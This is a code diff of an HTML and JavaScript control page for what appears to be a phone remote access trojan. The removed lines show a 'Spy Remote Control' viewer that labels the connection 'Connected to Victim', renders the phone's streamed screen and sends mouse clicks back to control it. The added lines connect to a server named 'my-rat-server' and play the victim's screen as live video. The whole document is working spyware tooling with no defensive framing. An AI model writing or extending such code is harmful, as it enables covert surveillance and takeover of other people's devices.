@@ -1,82 +1,42 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>Spy Remote Control</title>
+    <title>Real-Time Spy Screen</title>
     <style>
-        body { margin: 0; background: #1a1a1a; overflow: hidden; font-family: sans-serif; }
-        #viewport {
-            width: 100vw; height: 100vh; display: flex; justify-content: center; align-items: center;
-            background: #000; cursor: crosshair; /* Mouse pointer style */
-        }
-        canvas {
-            max-width: 100%; max-height: 100%;
-            box-shadow: 0 0 20px rgba(0,0,0,0.5);
-        }
-        #status {
-            position: absolute; top: 10px; left: 10px; color: #0f0; font-size: 14px;
-        }
+        body { font-family: Arial, sans-serif; background: #222; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        #container { text-align: center; }
+        #videoFeed { width: 640px; height: 480px; background: black; border: 2px solid #fff; }
     </style>
 </head>
 <body>
-    <div id="status">Connecting...</div>
-    <div id="viewport">
-        <canvas id="screen"></canvas>
+    <div id="container">
+        <h1>Live Screen Mirror</h1>
+        <video id="screenVideo" autoplay playsinline style="width: 100%; max-width: 640px;"></video>
     </div>
 
     <script>
-        const canvas = document.getElementById('screen');
-        const ctx = canvas.getContext('2d');
-        const status = document.getElementById('status');
-        
-        // Connect to WebSocket Server
-        const ws = new WebSocket('ws://YOUR_SERVER_IP:8080');
+        const video = document.getElementById('screenVideo');
+        const socket = new WebSocket('wss://my-rat-server-uyzy.onrender.com');
 
-        ws.onopen = () => {
-            status.textContent = "Connected to Victim";
-            status.style.color = "#0f0";
-        };
+        socket.onopen = () => console.log('Connected to spy server');
 
-        ws.onclose = () => {
-            status.textContent = "Disconnected";
-            status.style.color = "red";
-        };
-
-        // Receive Video Stream from Phone
-        ws.onmessage = (event) => {
-            const data = JSON.parse(event.data);
-            
-            if (data.type === 'screen') {
-                // Draw the image received from the phone
-                const img = new Image();
-                img.onload = () => {
-                    canvas.width = img.width;
-                    canvas.height = img.height;
-                    ctx.drawImage(img, 0, 0);
-                };
-                img.src = 'data:image/jpeg;base64,' + data.image;
-            } else if (data.type === 'click') {
-                // Optional: Visual feedback if the phone sends back confirmation
-                console.log("Click confirmed by phone");
+        socket.onmessage = (event) => {
+            // Check if the message is a buffer (video frame)
+            if (event.data instanceof Blob || event.data instanceof ArrayBuffer) {
+                // Convert to a readable format for the video tag
+                const blob = new Blob([event.data], { type: 'video/mp4' });
+                video.src = URL.createObjectURL(blob);
+            } else {
+                // It's a JSON command (click)
+                const data = JSON.parse(event.data);
+                if (data.type === 'click') {
+                    console.log('Received click:', data.x, data.y);
+                    // You can add visual feedback here
+                }
             }
         };
 
-        // Send Clicks from PC to Phone
-        canvas.addEventListener('mousedown', (e) => {
-            const rect = canvas.getBoundingClientRect();
-            // Calculate relative coordinates based on canvas size vs screen size
-            const scaleX = canvas.width / rect.width;
-            const scaleY = canvas.height / rect.height;
-            
-            const x = Math.floor((e.clientX - rect.left) * scaleX);
-            const y = Math.floor((e.clientY - rect.top) * scaleY);
-
-            ws.send(JSON.stringify({
-                type: 'click',
-                x: x,
-                y: y,
-                button: e.button // 0=left, 1=middle, 2=right
-            }));
-        });
+        socket.onerror = (error) => console.error('WebSocket Error:', error);
     </script>
 </body>
-  </html>
+</html>
